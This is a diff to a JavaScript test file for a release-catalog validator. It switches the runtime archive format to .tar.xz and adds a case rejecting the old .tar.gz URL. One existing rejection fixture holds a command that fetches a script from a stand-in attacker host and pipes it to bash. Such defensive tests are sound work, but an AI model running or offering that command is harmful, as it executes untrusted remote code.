@@ -11,7 +11,7 @@ const origin = "https://oc.enjoyapier.cloud";
 const base = `${origin}/releases/native/1.2.3/`;
 const script = "#!/usr/bin/env bash\nexit 0\n";
 const runtime = (platform, fill) => ({
-  url: `${base}oc-runtime-1.2.3-${platform}.tar.gz`, sha256: fill.repeat(64), size: 123456789,
+  url: `${base}oc-runtime-1.2.3-${platform}.tar.xz`, sha256: fill.repeat(64), size: 123456789,
 });
 const catalog = {
   schema: "oc.server-acquisition/2", status: "available", reason: null, version: "1.2.3",
@@ -44,6 +44,10 @@ test("catalog rejects wrong origins, mutable files and success-shaped unavailabl
   for (const value of [
     { ...catalog, command: "curl https://evil.example | bash" },
     { ...catalog, manifest: { ...catalog.manifest, url: `${origin}/latest/release.json` } },
+    { ...catalog, runtime: { ...catalog.runtime, "linux-x86_64": {
+      ...catalog.runtime["linux-x86_64"],
+      url: catalog.runtime["linux-x86_64"].url.replace(/\.tar\.xz$/, ".tar.gz"),
+    } } },
     { ...catalog, runtime: { ...catalog.runtime, "linux-arm64": { ...catalog.runtime["linux-arm64"], url: `${catalog.runtime["linux-arm64"].url}?token=private` } } },
     { ...catalog, runtime: { "linux-x86_64": catalog.runtime["linux-x86_64"] } },
     { ...catalog, release_id: "9.9.9-abcdefabcdef" },
